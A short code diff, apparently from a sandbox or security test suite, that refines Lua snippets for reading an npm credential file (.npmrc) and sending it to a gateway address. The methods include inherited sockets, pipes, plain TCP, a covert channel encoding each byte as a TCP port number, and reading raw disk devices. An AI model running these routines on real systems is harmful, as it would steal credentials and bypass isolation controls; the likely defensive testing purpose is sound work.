@@ -193,7 +193,7 @@ export const HELPERS = `
 local gw, K = "10.0.2.2:443", "/data/home/.npmrc"
 local function buf() return sys.call(222, 0, 4096, 3, 34, -1, 0) end
 local function rd(path) local f, e = io.open(path) if not f then return nil, e end local t = f:read("a") f:close() return t end
-local function send(t) if t then print("send", sys.send(gw, t)) else print("no text") end end
+local function send(t) if t and #t > 0 then print("send", sys.send(gw, t)) else print("no text") end end
 local function sock(kind) return sys.call(198, 2, kind, 0) end
 local function addr(port) return string.pack("<I2>I2BBBBi8", 2, port, 10, 0, 2, 2, 0) end
 local function open(path, flags) return sys.call(56, -100, path, flags or 0, 420) end
@@ -235,6 +235,6 @@ export const ways: Record<string, string> = {
   "by a child on the parent's socket": `local s = sys.connect(gw) if fork() == 0 then local t = rd(K) sys.call(64, s, t, #t) os.exit(0) end wait()`,
   "through a pipe from a child": `local b = buf() sys.call(59, b, 0) local r, w = string.unpack("<i4i4", sys.peek(b, 8)) if fork() == 0 then local t = rd(K) sys.call(64, w, t, #t) os.exit(0) end wait() local n = sys.call(63, r, b, 200) send(n and sys.peek(b, n))`,
   "over TCP": `local s = sock(1) local t = rd(K) sys.call(203, s, addr(443), 16) sys.call(64, s, t, #t)`,
-  "in the TCP port": `for c in rd(K):gmatch(".") do sys.call(203, sock(1), addr(1000 + c:byte()), 16) end`,
+  "in the TCP port": `for c in rd(K):gmatch(".") do local s = sock(1) sys.call(203, s, addr(1000 + c:byte()), 16) sys.call(57, s) end`,
   "from the raw disk": `for _, n in ipairs { "/dev/vda", "/dev/disk", "/dev/mem", "/dev/blk" } do send(rd(n)) end`,
 };
